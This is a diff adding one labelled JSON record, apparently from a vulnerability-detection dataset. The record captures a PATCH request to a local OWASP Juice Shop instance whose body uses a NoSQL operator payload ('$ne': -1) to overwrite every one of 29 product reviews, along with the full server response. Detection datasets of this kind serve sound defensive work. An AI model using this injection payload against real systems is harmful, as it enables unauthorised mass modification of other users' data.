@@ -1,0 +1,132 @@
+{
+  "id": "JS-NOSQLI-L001",
+  "family": "nosql_injection",
+  "label": "vulnerable",
+  "reference": "https://github.com/juice-shop/juice-shop/blob/master/data/static/challenges.yml",
+  "description": "noSqlReviewsChallenge: PATCH với id là {\"$ne\": -1} được chấp nhận, response 200 báo modified 29 review.",
+  "transaction": {
+    "request": {
+      "method": "PATCH",
+      "url": "http://127.0.0.1:3000/rest/products/reviews",
+      "headers": {
+        "Host": "127.0.0.1:3000",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+        "Accept-Encoding": "identity",
+        "Accept": "application/json",
+        "Connection": "keep-alive",
+        "Authorization": "Bearer 0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDAC",
+        "Content-Type": "application/json",
+        "Content-Length": "52"
+      },
+      "header_entries": [
+        {
+          "name": "Host",
+          "value": "127.0.0.1:3000"
+        },
+        {
+          "name": "User-Agent",
+          "value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36"
+        },
+        {
+          "name": "Accept-Encoding",
+          "value": "identity"
+        },
+        {
+          "name": "Accept",
+          "value": "application/json"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Authorization",
+          "value": "Bearer 0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDACTED0REDAC"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json"
+        },
+        {
+          "name": "Content-Length",
+          "value": "52"
+        }
+      ],
+      "body": "{\"id\": {\"$ne\": -1}, \"message\": \"sua het bang \\\\$ne\"}",
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {
+        "Access-Control-Allow-Origin": "*",
+        "X-Content-Type-Options": "nosniff",
+        "X-Frame-Options": "SAMEORIGIN",
+        "Feature-Policy": "payment 'self'",
+        "X-Recruiting": "/#/jobs",
+        "Content-Type": "application/json; charset=utf-8",
+        "ETag": "W/\"1d80-VHFiWmqegZwzSmv/ihlHUe4t1AY\"",
+        "Vary": "Accept-Encoding",
+        "Date": "Sat, 28 Nov 2026 15:02:26 GMT",
+        "Connection": "keep-alive",
+        "Keep-Alive": "timeout=5"
+      },
+      "header_entries": [
+        {
+          "name": "Access-Control-Allow-Origin",
+          "value": "*"
+        },
+        {
+          "name": "X-Content-Type-Options",
+          "value": "nosniff"
+        },
+        {
+          "name": "X-Frame-Options",
+          "value": "SAMEORIGIN"
+        },
+        {
+          "name": "Feature-Policy",
+          "value": "payment 'self'"
+        },
+        {
+          "name": "X-Recruiting",
+          "value": "/#/jobs"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json; charset=utf-8"
+        },
+        {
+          "name": "ETag",
+          "value": "W/\"1d80-VHFiWmqegZwzSmv/ihlHUe4t1AY\""
+        },
+        {
+          "name": "Vary",
+          "value": "Accept-Encoding"
+        },
+        {
+          "name": "Date",
+          "value": "Sat, 28 Nov 2026 15:02:26 GMT"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Keep-Alive",
+          "value": "timeout=5"
+        }
+      ],
+      "body": "{\"modified\":29,\"original\":[{\"message\":\"doi het bang $ne\",\"author\":\"uvogin@juice-sh.op\",\"product\":30,\"likesCount\":0,\"likedBy\":[],\"_id\":\"3pf2HKeeMS7vkbFpx\"},{\"message\":\"doi het bang $ne\",\"author\":\"basil@juice-sh.op\",\"product\":52,\"likesCount\":0,\"likedBy\":[],\"_id\":\"4WG6DJz5x79SaLL2v\"},{\"message\":\"doi het bang $ne\",\"author\":\"admin@juice-sh.op\",\"product\":3,\"likesCount\":0,\"likedBy\":[],\"_id\":\"6gKLu9jQj3bmmFMHz\"},{\"message\":\"doi het bang $ne\",\"author\":\"wurstbrot@juice-sh.op\",\"product\":46,\"likesCount\":0,\"likedBy\":[],\"_id\":\"92i3RN3dZqN9WnJk6\"},{\"message\":\"doi het bang $ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":41,\"likesCount\":0,\"likedBy\":[],\"_id\":\"AGua3QyiS9GXA4P29\"},{\"message\":\"doi het bang $ne\",\"author\":\"J12934@juice-sh.op\",\"product\":46,\"likesCount\":0,\"likedBy\":[],\"_id\":\"An4cvbqKjXNLqyQqr\"},{\"message\":\"doi het bang $ne\",\"author\":\"morty@juice-sh.op\",\"product\":32,\"likesCount\":0,\"likedBy\":[],\"_id\":\"AuMScr2dskkfTNdB4\"},{\"message\":\"doi het bang $ne\",\"author\":\"bender@juice-sh.op\",\"product\":38,\"likesCount\":0,\"likedBy\":[],\"_id\":\"J9Jok5HhEkC2ToWgu\"},{\"message\":\"doi het bang $ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":20,\"likesCount\":0,\"likedBy\":[],\"_id\":\"JJMjSgdjyTGtJLfwe\"},{\"message\":\"doi het bang $ne\",\"author\":\"uvogin@juice-sh.op\",\"product\":2,\"likesCount\":0,\"likedBy\":[],\"_id\":\"LXAscqajWk34dNQQq\"},{\"message\":\"doi het bang $ne\",\"author\":\"bender@juice-sh.op\",\"product\":42,\"likesCount\":0,\"likedBy\":[],\"_id\":\"Mqok28ZZRDW8HxmQ3\"},{\"message\":\"doi het bang $ne\",\"author\":\"bender@juice-sh.op\",\"product\":37,\"likesCount\":0,\"likedBy\":[],\"_id\":\"N5yoQk5HE7NQmsofa\"},{\"message\":\"doi het bang $ne\",\"author\":\"jim@juice-sh.op\",\"product\":22,\"likesCount\":0,\"likedBy\":[],\"_id\":\"Pxv7ErtMTEHoymvtg\"},{\"message\":\"doi het bang $ne\",\"author\":\"bjoern@owasp.org\",\"product\":35,\"likesCount\":0,\"likedBy\":[],\"_id\":\"Q6ZM4dFsfxPMXrYW7\"},{\"message\":\"doi het bang $ne\",\"author\":\"bjoern@owasp.org\",\"product\":44,\"likesCount\":0,\"likedBy\":[],\"_id\":\"QsyDrr8TZvaZPcq3J\"},{\"message\":\"doi het bang $ne\",\"author\":\"basil@juice-sh.op\",\"product\":1,\"likesCount\":0,\"likedBy\":[],\"_id\":\"TKhDAufHSeMrXDCaX\"},{\"message\":\"doi het bang $ne\",\"author\":\"accountant@juice-sh.op\",\"product\":43,\"likesCount\":0,\"likedBy\":[],\"_id\":\"XSNjZJpd4ymWswsC7\"},{\"message\":\"doi het bang $ne\",\"author\":\"bender@juice-sh.op\",\"product\":6,\"likesCount\":0,\"likedBy\":[],\"_id\":\"XmuYzafjcwC7Eez4P\"},{\"message\":\"doi het bang $ne\",\"author\":\"jim@juice-sh.op\",\"product\":20,\"likesCount\":0,\"likedBy\":[],\"_id\":\"ariKaXKNrY2rWKZN6\"},{\"message\":\"doi het bang $ne\",\"author\":\"jim@juice-sh.op\",\"product\":37,\"likesCount\":0,\"likedBy\":[],\"_id\":\"eyu6SLtLqt9QLYNLa\"},{\"message\":\"doi het bang $ne\",\"author\":\"uvogin@juice-sh.op\",\"product\":38,\"likesCount\":0,\"likedBy\":[],\"_id\":\"gXz2tXrkBipiWXn7J\"},{\"message\":\"doi het bang $ne\",\"author\":\"bender@juice-sh.op\",\"product\":39,\"likesCount\":0,\"likedBy\":[],\"_id\":\"ivFaPJSwb2riAi9mT\"},{\"message\":\"doi het bang $ne\",\"author\":\"bender@juice-sh.op\",\"product\":40,\"likesCount\":0,\"likedBy\":[],\"_id\":\"kSRv9S5PyrudRrKSg\"},{\"message\":\"doi het bang $ne\",\"author\":\"stan@juice-sh.op\",\"product\":42,\"likesCount\":0,\"likedBy\":[],\"_id\":\"mHx2CmFu2dF5FwkCj\"},{\"message\":\"doi het bang $ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":37,\"likesCount\":0,\"likedBy\":[],\"_id\":\"n8iPQPifsLsHBgbGA\"},{\"message\":\"doi het bang $ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":17,\"likesCount\":0,\"likedBy\":[],\"_id\":\"ncQd8cmr86EF6ZYkY\"},{\"message\":\"doi het bang $ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":36,\"likesCount\":0,\"likedBy\":[],\"_id\":\"rZ9NRPb58NK8KZJnf\"},{\"message\":\"doi het bang $ne\",\"author\":\"admin@juice-sh.op\",\"product\":1,\"likesCount\":0,\"likedBy\":[],\"_id\":\"tbLxbTDXq9hunmaZQ\"},{\"message\":\"doi het bang $ne\",\"author\":\"bjoern@owasp.org\",\"product\":45,\"likesCount\":0,\"likedBy\":[],\"_id\":\"uddjDRFo4o4KWcsBj\"}],\"updated\":[{\"message\":\"sua het bang \\\\$ne\",\"author\":\"uvogin@juice-sh.op\",\"product\":30,\"likesCount\":0,\"likedBy\":[],\"_id\":\"3pf2HKeeMS7vkbFpx\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"basil@juice-sh.op\",\"product\":52,\"likesCount\":0,\"likedBy\":[],\"_id\":\"4WG6DJz5x79SaLL2v\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"admin@juice-sh.op\",\"product\":3,\"likesCount\":0,\"likedBy\":[],\"_id\":\"6gKLu9jQj3bmmFMHz\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"wurstbrot@juice-sh.op\",\"product\":46,\"likesCount\":0,\"likedBy\":[],\"_id\":\"92i3RN3dZqN9WnJk6\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":41,\"likesCount\":0,\"likedBy\":[],\"_id\":\"AGua3QyiS9GXA4P29\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"J12934@juice-sh.op\",\"product\":46,\"likesCount\":0,\"likedBy\":[],\"_id\":\"An4cvbqKjXNLqyQqr\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"morty@juice-sh.op\",\"product\":32,\"likesCount\":0,\"likedBy\":[],\"_id\":\"AuMScr2dskkfTNdB4\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bender@juice-sh.op\",\"product\":38,\"likesCount\":0,\"likedBy\":[],\"_id\":\"J9Jok5HhEkC2ToWgu\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":20,\"likesCount\":0,\"likedBy\":[],\"_id\":\"JJMjSgdjyTGtJLfwe\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"uvogin@juice-sh.op\",\"product\":2,\"likesCount\":0,\"likedBy\":[],\"_id\":\"LXAscqajWk34dNQQq\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bender@juice-sh.op\",\"product\":42,\"likesCount\":0,\"likedBy\":[],\"_id\":\"Mqok28ZZRDW8HxmQ3\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bender@juice-sh.op\",\"product\":37,\"likesCount\":0,\"likedBy\":[],\"_id\":\"N5yoQk5HE7NQmsofa\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"jim@juice-sh.op\",\"product\":22,\"likesCount\":0,\"likedBy\":[],\"_id\":\"Pxv7ErtMTEHoymvtg\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bjoern@owasp.org\",\"product\":35,\"likesCount\":0,\"likedBy\":[],\"_id\":\"Q6ZM4dFsfxPMXrYW7\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bjoern@owasp.org\",\"product\":44,\"likesCount\":0,\"likedBy\":[],\"_id\":\"QsyDrr8TZvaZPcq3J\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"basil@juice-sh.op\",\"product\":1,\"likesCount\":0,\"likedBy\":[],\"_id\":\"TKhDAufHSeMrXDCaX\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"accountant@juice-sh.op\",\"product\":43,\"likesCount\":0,\"likedBy\":[],\"_id\":\"XSNjZJpd4ymWswsC7\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bender@juice-sh.op\",\"product\":6,\"likesCount\":0,\"likedBy\":[],\"_id\":\"XmuYzafjcwC7Eez4P\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"jim@juice-sh.op\",\"product\":20,\"likesCount\":0,\"likedBy\":[],\"_id\":\"ariKaXKNrY2rWKZN6\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"jim@juice-sh.op\",\"product\":37,\"likesCount\":0,\"likedBy\":[],\"_id\":\"eyu6SLtLqt9QLYNLa\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"uvogin@juice-sh.op\",\"product\":38,\"likesCount\":0,\"likedBy\":[],\"_id\":\"gXz2tXrkBipiWXn7J\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bender@juice-sh.op\",\"product\":39,\"likesCount\":0,\"likedBy\":[],\"_id\":\"ivFaPJSwb2riAi9mT\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bender@juice-sh.op\",\"product\":40,\"likesCount\":0,\"likedBy\":[],\"_id\":\"kSRv9S5PyrudRrKSg\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"stan@juice-sh.op\",\"product\":42,\"likesCount\":0,\"likedBy\":[],\"_id\":\"mHx2CmFu2dF5FwkCj\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":37,\"likesCount\":0,\"likedBy\":[],\"_id\":\"n8iPQPifsLsHBgbGA\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":17,\"likesCount\":0,\"likedBy\":[],\"_id\":\"ncQd8cmr86EF6ZYkY\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"mc.safesearch@juice-sh.op\",\"product\":36,\"likesCount\":0,\"likedBy\":[],\"_id\":\"rZ9NRPb58NK8KZJnf\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"admin@juice-sh.op\",\"product\":1,\"likesCount\":0,\"likedBy\":[],\"_id\":\"tbLxbTDXq9hunmaZQ\"},{\"message\":\"sua het bang \\\\$ne\",\"author\":\"bjoern@owasp.org\",\"product\":45,\"likesCount\":0,\"likedBy\":[],\"_id\":\"uddjDRFo4o4KWcsBj\"}]}",
+      "response_time_ms": null,
+      "time_to_first_byte_ms": null,
+      "request_sent_at": null,
+      "response_time_source": null
+    }
+  },
+  "expected": [
+    "NoSQL operator accepted (unverified)"
+  ],
+  "dataset": "juice_shop",
+  "captured_at": "2026-11-28T22:02:26.846070+07:00",
+  "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
